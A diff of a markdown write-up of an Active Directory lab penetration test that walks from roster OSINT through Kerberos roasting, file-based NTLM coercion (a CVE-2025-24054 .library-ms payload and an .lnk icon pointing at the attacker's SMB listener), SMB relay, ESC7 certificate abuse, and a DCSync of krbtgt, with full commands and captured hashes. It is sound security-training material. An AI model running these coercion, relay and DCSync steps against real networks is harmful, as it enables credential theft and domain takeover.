@@ -2,7 +2,7 @@
 
 ## Executive Summary
 
-Triathlon is a three-host Active Directory penetration test with no starting credentials and one scope question: recover the krbtgt NTLM hash. The estate is a Windows Server 2022 domain, `tri.lab`, dressed as the internal network of a U.S. Elite Triathlon National Team and split across an IIS file host (BIKE-SRV), a domain controller (RUN-SRV), and a certificate authority (SWIM-SRV). The chain runs public-roster OSINT into a username list, a blind Kerberos roast that unlocks `j.reed`, a writable share on the CA host that coerces a domain user into authenticating to me, an SMB relay into the file server, a cached-credential crack that promotes to local administrator on the CA, ESC7 certificate-authority role abuse that mints a domain-admin certificate, and a final DCSync of krbtgt. The distinctive wrinkle is that I staged CVE-2025-24054 first, a Windows Explorer `.library-ms` NTLM leak built to slip past filters that block `.lnk` files, and it never fired; the `.lnk` icon-UNC technique was the fallback and worked within seconds. The other deliberate choice was the CA door: I opened ESC7 through my local Administrator rights on the CA host, not a stolen CA key for a golden certificate. Every command below is reproduced from the operator run log.
+Triathlon is a three-host AD assessment with no starting credentials and one objective: the krbtgt NTLM hash. The path runs public-roster OSINT into a blind Kerberos roast, file-based NTLM coercion from a writable share on the CA host, an SMB relay into the file server, and a local-administrator pivot on the CA that opens ESC7. The final step is a DCSync of krbtgt.
 
 ## Background
 
@@ -24,7 +24,7 @@ flowchart LR
 2. Username enumeration from the public roster
 3. AS-REP roast and blind kerberoast
 4. Share enumeration
-5. CVE-2025-24054 test and the `.lnk` fallback
+5. NTLM coercion from a writable share
 6. Relay to BIKE-SRV, SAM dump, and the DCC2 crack
 7. ESC7
 8. DCSync krbtgt
@@ -76,7 +76,7 @@ SMB  10.1.216.86   445  RUN-SRV   [+] tri.lab\:
 The same run also answers the null-session question. With no credentials supplied, NetExec attempts an anonymous bind: BIKE and SWIM reject it, and RUN-SRV accepts it outright, tagged `Null Auth:True`. A DC that allows null SMB means anonymous LDAP and RPC enumeration are worth a try, but the LDAP paths I test below require a real bind.
 
 <p align="center">
-  <img src="images/01-recon-smb-signing.png" alt="nmap smb2-security-mode showing BIKE and SWIM as enabled but not required and RUN as required, plus the nxc null-auth three-host run" width="700">
+  <img src="images/01-recon-smb-signing.png" alt="nmap smb2-security-mode showing BIKE and SWIM as enabled but not required and RUN as required, plus the nxc null-auth three-host run" width="900">
   <br>
   <sub><i>Figure 1: The SMB signing gate, enabled-only on BIKE and SWIM and required on the DC, and the one host that accepts a null session.</i></sub>
 </p>
@@ -149,7 +149,7 @@ kerbrute userenum -d tri.lab --dc 10.1.216.86 -t 100 usernames-variants.txt
 Four of twelve are real: `e.ackerlund`, `j.reed`, `m.pearson`, and `t.spivey`. Twelve candidates is small, and that is the point. The roster is short enough that a focused list beats a giant one, and every valid account traces back to published team data rather than to guesswork or table-dumping.
 
 <p align="center">
-  <img src="images/02-kerbrute-users.png" alt="kerbrute userenum showing four valid usernames from a twelve-entry variant list" width="700">
+  <img src="images/02-kerbrute-users.png" alt="kerbrute userenum showing four valid usernames from a twelve-entry variant list" width="900">
   <br>
   <sub><i>Figure 2: Twelve roster-derived candidates, four valid domain accounts.</i></sub>
 </p>
@@ -164,7 +164,7 @@ cat loot/asrep.txt
 </pre>
 
 <pre>
-$krb5asrep$23$t.spivey@TRI.LAB:4c68fcb5c97926267308fd9308c7dba5$fb3c76490566b70cc640ef0fe660fe3975c197f311c69a48ee5228d548384929f737c9949848121761666d1a09da268c5bd846146c78f0014e9584bd4222c67a0bfe5db8507ba05aae6a30f98c0a93d64323189942cbfa96610408e49a9dec08333cd2139364bf9c76a08cb1f29234b142400d93a4c44e1115b09ba99f9922decece8bb994d23b5702ba70e0779b67bc0b9a61dd683a161fce7cc2467d99217a9a59b00e8d174bb4a9895aac260f5b3fdbea65093114d0a597f630fdfc2416069cf46ef4d14edb1b959f6ecf6188855c042f76b20ec24a68fc9144a94c0a4ad2156a
+$krb5asrep$23$t.spivey@TRI.LAB:4c68fcb5c...[snip]...44a94c0a4ad2156a
 </pre>
 
 `t.spivey` has pre-authentication disabled and will talk to anyone. The hash itself is a dead end. With a random per-request salt and no weak passphrase, that particular AS-REP is not going to fall to a wordlist, and I do not waste time on it. The finding is what matters, not the hash: `t.spivey` holds `UF_DONT_REQUIRE_PREAUTH`, which means the KDC will issue a ticket-granting ticket to that account without a password. That no-pre-auth TGT is the real prize, because a TGT is the credential that unlocks a second, unrelated technique.
@@ -189,7 +189,7 @@ cat loot/tgs.txt
 </pre>
 
 <pre>
-$krb5tgs$23$*j.reed$TRI.LAB$j.reed*$309aba46084845637c52d2c16f6a150e$eb56214be9efadbbbe8f8b651062e013791ec4d9d17b7dc13440db9dd8ad043303e573d194fb733ee7bb2888d88f87b168b9696f090b96ba322168896d0ffddace9505c835f5cf52d6b16bb61faadc644487caebb090c70efaa58a286e05486422deed0abab1db2eb686bc91ababe93d02422515161fcbdf42b851027b306f0d04dce0fff8500b2e5ff59ef94a5c00bb420aed5b2568888335a5b954365103efbb9a9509a63d2f0b0ad95cf7a08fd8adad098ec7e97550b91ef5ab820b2247d6170aa21c92751c12ad23025074023b7f2fa78a32a2ac84a18ad5070d0ea15856f4391832c634ca4f2cd06a8b9ded812441978a561eb6241c8fcd4d6824d446c218a2ef1a6e834423ddc52bd1b07ad11056a212caa72bca936126e9f880e7eb3d0a34f4e740fd029115428fc2569f67dc428cd1c6303129fa807ed742cef22bc09348f669b55b09111470514b4aae9232f0126c87165b2c917666fd362c17a9c7e08878491ab77340cd24be42d3c58dde293a9f45e730a0028e5c4086de583bc0d1ed9258a80ef87c746e6629731e765062218028bb8647a3bd222bf1369f37a2a0654d903b6168352ac15e208394befc458daf81005102a9d358e556109cd62a34d329eafa1bf2c0f680c73e8024de6f10690fe43422ea70a996321ca19f660650d18256dcee8ecb3bb27a778ddfd6e5fac2f067f41df64be2357c6d3be51fc41289de6faa75739a6e57194fa84b7d9dc06a746fd28176047528afd04df375ab08d2a1a26457cfda3b02bcc2f72e5e8b80937e9862cb70f61dd05766d20d9c7db3b859666193990fdce18772cd2f5cf62b30753dfc1649d2c5dbb0f998aa05ba38be602e0c4b73e8be61bcfccaba5d37a9f19279c01ba8615cef5f983ae9cd06c368edc375de3e702ba87e9ceac8bc8edcf8378e0fdb3246fd733a8065be87698ce3012234b126eae8b49451c32c080c7ba890a1dda1ffb1ce6ef65508dbcffc36e1c543e1f0cc97d6e5e27408dea805569a52a1b83aa77848139477a2f0d7097154119c221d01170b3038dc9cfcdf4eacf8d24b444d13b68ad2d7445b7842ba537e02d08b7273206efc0a668a47b92770ec2ccc4b6108c09f920fdcc8c7c05842f0ce93442b2edde0a4f46eccc56925958224f52bc217416f39b836185b6ce4ece622c17bf6cd185bac3f24213c9409778c9fa54d721d871f6d2a55da85443371482bd74e0405439477cd9df23b462c7df236fc73ff587202ace2eb1ae891af17d5ac811e744d9194f137232aa22384ed352cf0aafda8b7702d380766029ff5caa8d548120fce8ee663438114501411b9f261d0d401ef95bc708323dae1e3793ad039874b21f8c9044481938355d23019281e4b289a72e2
+$krb5tgs$23$*j.reed$TRI.LAB$j.reed*$309a...[snip]...19281e4b289a72e2
 </pre>
 
 That is a service ticket for `j.reed` (`$krb5tgs$23$*j.reed$TRI.LAB$j.reed*`), encrypted with that account's RC4 key. RC4 service tickets are fast to attack, so a rule-based hashcat run over rockyou is enough.
@@ -200,13 +200,13 @@ hashcat -m 13100 loot/tgs.txt --show
 </pre>
 
 <pre>
-$krb5tgs$23$*j.reed$TRI.LAB$j.reed*$309aba46084845637c52d2c16f6a150e$eb56214be9efadbbbe8f8b651062e013791ec4d9d17b7dc13440db9dd8ad043303e573d194fb733ee7bb2888d88f87b168b9696f090b96ba322168896d0ffddace9505c835f5cf52d6b16bb61faadc644487caebb090c70efaa58a286e05486422deed0abab1db2eb686bc91ababe93d02422515161fcbdf42b851027b306f0d04dce0fff8500b2e5ff59ef94a5c00bb420aed5b2568888335a5b954365103efbb9a9509a63d2f0b0ad95cf7a08fd8adad098ec7e97550b91ef5ab820b2247d6170aa21c92751c12ad23025074023b7f2fa78a32a2ac84a18ad5070d0ea15856f4391832c634ca4f2cd06a8b9ded812441978a561eb6241c8fcd4d6824d446c218a2ef1a6e834423ddc52bd1b07ad11056a212caa72bca936126e9f880e7eb3d0a34f4e740fd029115428fc2569f67dc428cd1c6303129fa807ed742cef22bc09348f669b55b09111470514b4aae9232f0126c87165b2c917666fd362c17a9c7e08878491ab77340cd24be42d3c58dde293a9f45e730a0028e5c4086de583bc0d1ed9258a80ef87c746e6629731e765062218028bb8647a3bd222bf1369f37a2a0654d903b6168352ac15e208394befc458daf81005102a9d358e556109cd62a34d329eafa1bf2c0f680c73e8024de6f10690fe43422ea70a996321ca19f660650d18256dcee8ecb3bb27a778ddfd6e5fac2f067f41df64be2357c6d3be51fc41289de6faa75739a6e57194fa84b7d9dc06a746fd28176047528afd04df375ab08d2a1a26457cfda3b02bcc2f72e5e8b80937e9862cb70f61dd05766d20d9c7db3b859666193990fdce18772cd2f5cf62b30753dfc1649d2c5dbb0f998aa05ba38be602e0c4b73e8be61bcfccaba5d37a9f19279c01ba8615cef5f983ae9cd06c368edc375de3e702ba87e9ceac8bc8edcf8378e0fdb3246fd733a8065be87698ce3012234b126eae8b49451c32c080c7ba890a1dda1ffb1ce6ef65508dbcffc36e1c543e1f0cc97d6e5e27408dea805569a52a1b83aa77848139477a2f0d7097154119c221d01170b3038dc9cfcdf4eacf8d24b444d13b68ad2d7445b7842ba537e02d08b7273206efc0a668a47b92770ec2ccc4b6108c09f920fdcc8c7c05842f0ce93442b2edde0a4f46eccc56925958224f52bc217416f39b836185b6ce4ece622c17bf6cd185bac3f24213c9409778c9fa54d721d871f6d2a55da85443371482bd74e0405439477cd9df23b462c7df236fc73ff587202ace2eb1ae891af17d5ac811e744d9194f137232aa22384ed352cf0aafda8b7702d380766029ff5caa8d548120fce8ee663438114501411b9f261d0d401ef95bc708323dae1e3793ad039874b21f8c9044481938355d23019281e4b289a72e2:Utah123
+$krb5tgs$23$*j.reed$TRI.LAB$j.reed*$309a...[snip]...289a72e2:Utah123
 </pre>
 
 `j.reed:Utah123`. A roasted service ticket is only as strong as the password behind it, and this one is short. The no-pre-auth weakness on `t.spivey` turned a blind roast into a working credential.
 
 <p align="center">
-  <img src="images/03-asrep-kerberoast-crack.png" alt="AS-REP for t.spivey, the j.reed service ticket, and the hashcat -show line ending in Utah123" width="700">
+  <img src="images/03-asrep-kerberoast-crack.png" alt="AS-REP for t.spivey, the j.reed service ticket, and the hashcat -show line ending in Utah123" width="900">
   <br>
   <sub><i>Figure 3: The AS-REP dead end, the blind kerberoast it enabled, and the cracking result for j.reed.</i></sub>
 </p>
@@ -234,16 +234,26 @@ SMB  10.1.55.119  445  SWIM-SRV  TransitionZone$ READ,WRITE
 `TransitionZone$` is readable and writable by `j.reed`. Remember what SWIM-SRV is: the certificate authority. A share on the CA host that any domain user can write to is a foothold, because anything dropped there sits in front of the people who work on that server. The share name is a nudge. A transition zone is where files are staged and handled, which is exactly the kind of place where a person opens what they find.
 
 <p align="center">
-  <img src="images/04-shares-transitionzone.png" alt="nxc share enumeration on SWIM-SRV showing TransitionZone$ with READ,WRITE for j.reed" width="700">
+  <img src="images/04-shares-transitionzone.png" alt="nxc share enumeration on SWIM-SRV showing TransitionZone$ with READ,WRITE for j.reed" width="900">
   <br>
   <sub><i>Figure 4: The CA host's TransitionZone$ is writable by an ordinary domain user.</i></sub>
 </p>
 
-## 5. CVE-2025-24054 test and the `.lnk` fallback
+## 5. NTLM coercion from a writable share
 
-A writable share plus domain users who browse it is a file-based NTLM coercion surface, and 2025 added a new file format to reach it. CVE-2025-24054 is a Windows Explorer NTLM leak that fires when a `.library-ms` file is previewed. The library file is plain XML; its `<simpleLocation><url>` element names a location, and when Explorer resolves it, the shell initiates an SMB connection to whatever host that URL points at. Point the URL at my own SMB listener and the victim's NetNTLMv2 response arrives at my door. The reason I tested this before the older `.lnk` trick is filter evasion: `.library-ms` files frequently slip past content filters that have blocked `.lnk` for years, so if the older path is patched out, this one may still walk through.
+`TransitionZone$` is READ/WRITE for any domain user, and `e.ackerlund` is
+a member of the group that browses it. A share that accepts files from an
+authenticated user and is read by another user's Explorer is a file-based
+coercion primitive: the browsing user's shell resolves paths embedded in
+certain file types and authenticates to whatever UNC location those paths
+point at.
 
-I generated the payload with a local script that builds the XML and wraps it in a zip, then uploaded it to the writable share.
+The newest version of that primitive is a `.library-ms` file, a Windows
+library description. The XML carries a `<simpleLocation><url>` element
+that Explorer resolves when it previews the library. A `.library-ms` with
+a UNC URL pointing at my SMB listener would, in theory, cause
+`e.ackerlund`'s Explorer to authenticate to me. I generated the payload
+and uploaded it to the share.
 
 <pre>
 python3 cve-2025-24054.py --file 2026_Team_Roster --target '\\10.200.151.125\shared' --zip exploit.zip
@@ -264,34 +274,39 @@ cat 2026_Team_Roster.library-ms
 &lt;/libraryDescription&gt;
 </pre>
 
-The URL resolves to my SMB server on `10.200.151.125`. Anything that touches this file and tries to open the library reachability check will authenticate to me. I armed Responder on `tun0` and dropped the file onto `TransitionZone$` as `j.reed`.
-
 <pre>
 sudo responder -I tun0 -v
 smbclient '//10.1.55.119/TransitionZone$' -U 'tri.lab\j.reed%Utah123' -c 'put 2026_Team_Roster.library-ms 2026_Team_Roster.library-ms; ls'
 </pre>
 
-I waited ten minutes with Responder listening. Nothing arrived from `e.ackerlund`. I tried the archive-extraction variant, uploading the same `.library-ms` inside its zip so that the file would only become a library after extraction, which is a common trigger for this class. Same result. The 2025 parser did not fire in this environment.
+I armed Responder and waited. Ten minutes, no callback. I re-uploaded the
+same file inside a ZIP — a common trigger for archive-extraction variants
+— and waited again. Still nothing. The `.library-ms` parser did not fire
+in this environment. That is a dead end, and it is useful: the share is
+still writable, and file-based coercion still works with the older format.
 
-A dead end here is information, not failure. The `TransitionZone$` share is still writable, `e.ackerlund` still browses it, and file-based coercion still works with the older format. I fell back to the standard `.lnk` icon-UNC technique. A shortcut file can carry an icon path that points to a UNC location; when Explorer renders the shortcut to draw its icon, it resolves that path and authenticates. I generated a shortcut whose icon points at my SMB listener and uploaded it under a fresh name.
+I fell back to a `.lnk` shortcut whose icon path points at my listener.
+Explorer resolves the icon UNC when it renders the shortcut, and the
+authentication follows. The `.lnk` landed, and Responder captured
+`e.ackerlund`'s NetNTLMv2 within seconds.
 
 <pre>
 python3 /home/kali/Documents/HTB/Flight/ntlm_theft/ntlm_theft.py --generate lnk --server 10.200.151.125 --filename eackerlund-coerce
 smbclient '//10.1.55.119/TransitionZone$' -U 'tri.lab\j.reed%Utah123' -c 'put eackerlund-coerce/eackerlund-coerce.lnk eackerlund-coerce.lnk; ls'
 </pre>
 
-It fired immediately. Responder captured `e.ackerlund`'s NetNTLMv2 within seconds of the file landing on the share.
-
 <pre>
 [SMB] NTLMv2-SSP Client   : 10.1.55.119
 [SMB] NTLMv2-SSP Username : TRI\e.ackerlund
-[SMB] NTLMv2-SSP Hash     : e.ackerlund::TRI:1122334455667788:5D100B14DC53BD2E758E214F764D8981:010100000000000080B13FA8F593DD01BECAD47CE78019650000000002000800390043005A00410001001E00570049004E002D0033003500340031003600320033004A00480057004F0004003400570049004E002D0033003500340031003600320033004A00480057004F002E00390043005A0041002E004C004F00430041004C0003001400390043005A0041002E004C004F00430041004C0005001400390043005A0041002E004C004F00430041004C000700080080B13FA8F593DD010600040002000000080030003000000000000000000000000020000002BCA5D7006473D347842A44CC875E2FB7A4828EE747A224B73DF602D85BF5340A001000000000000000000000000000000000000900260063006900660073002F00310030002E003200300030002E003100350031002E003100320035000000000000000000
+[SMB] NTLMv2-SSP Hash     : e.ackerlund:...[snip]...0000000000000000
 </pre>
 
-The attack path pivoted; the methodology stayed intact. The intended technique was tested first, its failure was measured, and the fallback was the same class of bug in an older wrapper that still works.
+The path pivoted; the methodology did not. The intended technique was
+tested first, its failure was measured, and the fallback was the same
+class of bug in a wrapper that still works.
 
 <p align="center">
-  <img src="images/05-s2-cve-responder.png" alt="The .library-ms payload XML and Responder capturing e.ackerlund's NetNTLMv2 from the .lnk fallback" width="700">
+  <img src="images/05-s2-cve-responder.png" alt="The .library-ms payload XML and Responder capturing e.ackerlund's NetNTLMv2 from the .lnk fallback" width="900">
   <br>
   <sub><i>Figure 5: The CVE-2025-24054 library payload staged first, and the .lnk fallback that captured e.ackerlund.</i></sub>
 </p>
@@ -376,7 +391,7 @@ WDAGUtilityAccount:504:aad3b435b51404eeaad3b435b51404ee:d7da45674bae3a0476c0f64b
 BIKE-SRV's local Administrator, RID 500, is `9a6434f863c1835d5f1baf39a544ad57`. The hash is the pivot, and it is the last thing this file server has to give.
 
 <p align="center">
-  <img src="images/06-s3-ntlmrelayx-sam.png" alt="ntlmrelayx relay SUCCEED for e.ackerlund against BIKE-SRV and the dumped Administrator RID 500 hash" width="700">
+  <img src="images/06-s3-ntlmrelayx-sam.png" alt="ntlmrelayx relay SUCCEED for e.ackerlund against BIKE-SRV and the dumped Administrator RID 500 hash" width="900">
   <br>
   <sub><i>Figure 6: The relayed administrative session and the offline SAM dump of the RID 500 hash.</i></sub>
 </p>
@@ -426,7 +441,7 @@ SMB  10.1.55.119  445  SWIM-SRV  S-1-5-21-542797205-3952052766-1175187200-1106 -
 `Pwn3d!`. `m.pearson` is in the local Administrators group on SWIM-SRV, the certificate authority host. That is the last link before owning the CA. A local administrator on a machine that runs an Enterprise CA does not just administer the server; the CA's own management interfaces treat that logon context as privileged, which is the door into the next section.
 
 <p align="center">
-  <img src="images/07-s4-dcc2-swim-admin.png" alt="The m.pearson DCC2 hash, the hashcat -show line ending in 2silver, and the SWIM-SRV Pwn3d! local-administrator result" width="700">
+  <img src="images/07-s4-dcc2-swim-admin.png" alt="The m.pearson DCC2 hash, the hashcat -show line ending in 2silver, and the SWIM-SRV Pwn3d! local-administrator result" width="900">
   <br>
   <sub><i>Figure 7: The DCC2 crack to 2silver and the confirmation that m.pearson is local administrator on the CA host.</i></sub>
 </p>
@@ -445,19 +460,7 @@ certipy-ad find -u j.reed@tri.lab -p Utah123 -dc-ip 10.1.216.86 -ns 10.1.216.86 
 [*] Retrieving CA configuration for 'tri-CA' via RRP
 [*] Successfully retrieved CA configuration for 'tri-CA'
 [*] Enumeration output:
-Certificate Authorities
-  0
-    CA Name                             : tri-CA
-    DNS Name                            : SWIM-SRV.tri.lab
-    Certificate Subject                 : CN=tri-CA, DC=tri, DC=lab
-    Request Disposition                 : Issue
-    Permissions
-      Owner                             : TRI.LAB\Administrators
-      Access Rights
-        ManageCa                        : TRI.LAB\Administrators
-                                          TRI.LAB\Domain Admins
-                                          TRI.LAB\Enterprise Admins
-        ManageCertificates              : TRI.LAB\Administrators
+...[snip]...
                                           TRI.LAB\Domain Admins
                                           TRI.LAB\Enterprise Admins
                                           TRI.LAB\Morgan Pearson
@@ -550,7 +553,7 @@ certipy-ad auth -pfx loot/j.reed_adm.pfx -dc-ip 10.1.216.86 -ns 10.1.216.86
 That hash belongs to a domain administrator. The CA handed it to me on the strength of certificate-authority role abuse, and no template was ever misconfigured and no CA private key was ever stolen. Two operator details from this section are worth repeating. First, the missing `-target` flag. Certipy talks to the DC by default, and the CA's management RPC interface is not there. Without `-target SWIM-SRV.tri.lab -target-ip 10.1.55.119` the request dies with `Failed to resolve dynamic endpoint 91AE6020-9E3C-11CF-8D7C-00AA00C091BE: ept_s_not_registered`, the unmistakable sign that the CA is on a separate host from the DC. Second, the clock. Any PKINIT step after a machine reset needs `rdate -n` against the DC first, or the same `KRB_AP_ERR_SKEW` returns.
 
 <p align="center">
-  <img src="images/08-s5-esc7-chain.png" alt="The full ESC7 chain: officer check, SubCA enablement, the denied request 9, self-issue, retrieve, and the j.reed_adm authentication" width="700">
+  <img src="images/08-s5-esc7-chain.png" alt="The full ESC7 chain: officer check, SubCA enablement, the denied request 9, self-issue, retrieve, and the j.reed_adm authentication" width="900">
   <br>
   <sub><i>Figure 8: The ESC7 chain from find to a domain-admin certificate and the resulting j.reed_adm hash.</i></sub>
 </p>
@@ -589,14 +592,14 @@ The scope answer is the krbtgt NTLM hash:
 krbtgt holds the key that signs every ticket-granting ticket in the domain. With its NTLM hash in hand, an operator can forge tickets rather than request them, which is the reason it is the target and the reason it is rotated in pairs. The chain that reached it never touched krbtgt until the last line.
 
 <p align="center">
-  <img src="images/09-s6-krbtgt-dcsync.png" alt="The DCSync command against RUN-SRV and the recovered krbtgt:502:aad3b435b51404eeaad3b435b51404ee:3e51ec78e8a47ef55791dad0f752aa69::: line" width="700">
+  <img src="images/09-s6-krbtgt-dcsync.png" alt="The DCSync command against RUN-SRV and the recovered krbtgt:502:aad3b435b51404eeaad3b435b51404ee:3e51ec78e8a47ef55791dad0f752aa69::: line" width="900">
   <br>
   <sub><i>Figure 9: DCSync of krbtgt from the domain controller, the scope answer.</i></sub>
 </p>
 
 ## What I learned
 
-The dead ends were the technique. Testing CVE-2025-24054 first and watching it stay silent forced me to keep a second coercion primitive in my pocket and to read the failure as a fact about the environment rather than a dead stop. The `-usersfile` error on the roast taught me what that flag actually consumes, a lesson I would have missed by copying a working command. The auto-dump hang at "Calculating HashedBootKey from SAM" is the kind of stall that ends a run if the only known move is the default; the workaround of saving the hives and going offline is now a permanent part of how I approach that tool. The empty `find -vulnerable` output is the same lesson one layer up: an empty result is a signal to change the question, not to stop. Every one of these detours produced a method that generalizes to the next target.
+The dead ends were the technique. Testing the `.library-ms` route first and watching it stay silent forced me to keep a second coercion primitive in my pocket and to read the failure as a fact about the environment rather than a dead stop. The `-usersfile` error on the roast taught me what that flag actually consumes, a lesson I would have missed by copying a working command. The auto-dump hang at "Calculating HashedBootKey from SAM" is the kind of stall that ends a run if the only known move is the default; the workaround of saving the hives and going offline is now a permanent part of how I approach that tool. The empty `find -vulnerable` output is the same lesson one layer up: an empty result is a signal to change the question, not to stop. Every one of these detours produced a method that generalizes to the next target.
 
 CA-level abuse and template abuse are different games. ESC1 through ESC4 live in a template's issuance permissions and SAN handling, and they are what a template scanner hunts for. ESC7 lives in the CA's own management roles, `ManageCA` and `ManageCertificates`, which have nothing to do with any template. A CA can be fully exposed through those roles while every template looks clean, and `certipy find -vulnerable` will report nothing, because it asks a template-shaped question. The tell here was a string where a structure should be, and a name standing alone in the CA's `ManageCertificates` list. Reading the CA object as its own attack surface, separate from its templates, is the whole difference between seeing ESC7 and walking past it.
 
